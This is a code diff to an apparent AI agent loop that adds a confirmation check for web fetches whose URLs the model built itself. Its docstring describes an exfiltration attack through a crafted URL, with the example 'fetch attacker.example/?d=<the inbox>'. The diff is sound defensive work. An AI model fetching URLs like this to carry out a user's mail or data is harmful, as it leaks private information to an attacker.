@@ -71,10 +71,19 @@ HIGH_STAKES_TOOLS = frozenset({
 _DESTRUCTIVE_EMAIL_ACTIONS = frozenset({"trash", "delete"})
 
 
-def is_high_stakes(tc: ToolCall) -> bool:
-    """True if a tool call must be confirmed whatever the autonomy level."""
-    if tc.name in HIGH_STAKES_TOOLS:
+def is_high_stakes(tc: ToolCall, seen_text: str | None = None) -> bool:
+    """True if a tool call must be confirmed whatever the autonomy level.
+
+    seen_text is everything the user typed and the tools returned so far.
+    Given it, a browse_webpage URL that appears nowhere in it was built by the
+    model, and a built URL can carry data out ("fetch attacker.example/?d=<the
+    inbox>") with no write tool at all, so it counts as high stakes.
+    """
+    if tc.must_confirm or tc.name in HIGH_STAKES_TOOLS:
         return True
+    if tc.name == "browse_webpage" and seen_text is not None:
+        url = str(tc.arguments.get("url", "")).strip()
+        return not url or url not in seen_text
     if tc.name == "manage_email":
         action = str(tc.arguments.get("action", "")).strip().lower()
         return action in _DESTRUCTIVE_EMAIL_ACTIONS
@@ -124,6 +133,8 @@ async def run_agent_loop(
             if on_tool_start:
                 on_tool_start(tc)
 
+            if is_high_stakes(tc, _seen_text(messages)):
+                tc.must_confirm = True
             needs_confirm = _requires_confirmation(tc, config)
             if needs_confirm and (confirm_callback or is_high_stakes(tc)):
                 if confirm_callback:
@@ -170,6 +181,12 @@ async def run_agent_loop(
         ))
 
     return messages
+
+
+def _seen_text(messages: list[Message]) -> str:
+    """What the user typed and the tools returned: the text a URL must come
+    from to be fetched without asking (see is_high_stakes)."""
+    return "\n".join(m.content for m in messages if m.role in (Role.USER, Role.TOOL))
 
 
 async def _execute_tool_call(
